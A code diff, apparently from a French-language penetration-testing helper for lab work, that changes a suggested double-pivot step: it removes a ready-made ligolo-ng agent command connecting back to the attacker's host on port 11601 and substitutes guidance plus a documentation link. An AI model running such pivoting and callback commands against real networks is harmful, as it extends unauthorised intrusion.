@@ -969,19 +969,17 @@ def _side_quests(state: State) -> list[dict]:
                     "status": "todo", "severity": f.get("severity", "medium"),
                     "command": command, "ref": f.get("ref", ""), "auto": False})
     out += _extra_quests(state)
-    # Cette machine est elle-même un pivot (atteinte en passant par une autre) : si elle voit un
-    # réseau que le premier pivot ne voit pas, un deuxième agent ligolo-ng (même connexion retour,
-    # même ligolo-proxy déjà ouvert) l'étend sans rien de nouveau côté attaquant (Pro Labs).
+    # Cette machine est elle-même atteinte en passant par une autre : elle voit peut-être un réseau de plus. Pas de
+    # commande toute faite : celle d'un premier agent suppose qu'elle joint le LHOST, ce qui est rarement le cas ici.
     if state.via:
         out.append({"id": "side:pivot:double-ligolo", "line": "side", "cat": "pivot", "status": "todo",
                     "severity": "medium", "title": "Pivoter encore plus loin (double pivot ligolo-ng)",
-                    "why": f"Cette machine est elle-même atteinte en passant par « {state.via} ». Si elle voit "
-                           "un réseau que ce premier pivot ne voit pas, lance ICI ce même agent : il rejoint "
-                           "le ligolo-proxy déjà ouvert comme une deuxième session, sans rien installer de "
-                           "nouveau côté attaquant. Dans sa console : « session » (choisis la nouvelle), puis "
-                           "« ip route add <sous-réseau> dev ligolo ».",
-                    "command": f"agent -connect {state.lhost or 'LHOST'}:11601 -ignore-cert",
-                    "ref": "", "auto": False})
+                    "why": f"Cette machine est elle-même atteinte en passant par « {state.via} ». Regarde d'abord si elle voit "
+                           "un réseau que ce premier pivot ne voit pas (onglet Pivot, « Réseau interne vu depuis la "
+                           f"cible »). Attention : elle ne joint sans doute pas ton IP ({state.lhost or 'LHOST'}) directement, "
+                           "donc la commande du premier agent n'y marchera pas telle quelle. La documentation de "
+                           "ligolo-ng décrit ce cas.",
+                    "command": "", "ref": "https://github.com/nicocha30/ligolo-ng", "auto": False})
     # Chaque mot de passe trouvé : le rejouer sur les comptes de la machine.
     seen = set()
     for c in state.creds:
